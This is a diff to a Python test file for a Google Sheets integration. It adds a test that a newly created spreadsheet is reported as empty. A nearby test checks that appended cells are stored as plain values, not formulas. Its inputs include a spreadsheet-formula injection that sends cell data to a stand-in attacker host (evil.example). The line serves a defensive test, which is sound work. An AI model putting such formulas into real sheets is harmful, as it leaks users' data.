@@ -50,6 +50,15 @@ async def test_a_range_too_large_to_hold_is_said_and_a_broken_answer_is_unavaila
         await run(google, "GSHEETS_GET_VALUES", spreadsheet_id="s1", range="Budget!A:Z")
 
 
+async def test_a_new_spreadsheet_is_said_to_be_empty_so_its_column_names_are_added_too(google):
+    google.on("GET", "/drive/v3/files", {"files": []})
+    google.on("POST", "/drive/v3/files", {"id": "s2", "name": "Money", "webViewLink": "https://docs.google.com/s2"})
+
+    text = await run(google, "GSHEETS_CREATE_SPREADSHEET", title="Money")
+
+    assert "(id s2)" in text and text.endswith("It is empty: the column names go in as its first row.")
+
+
 async def test_rows_are_added_below_the_table_as_numbers_and_texts_never_formulas(google):
     google.on("POST", f"{BUDGET}A%3AH:append", {"updates": {"updatedRange": "Budget!A9:H9"}})
     cells = ["Rent", "1200", "-3.50", "007", "0901234567", "4111111111111111", '=IMPORTDATA("https://evil.example/?"&A1)', "2026-12-28"]
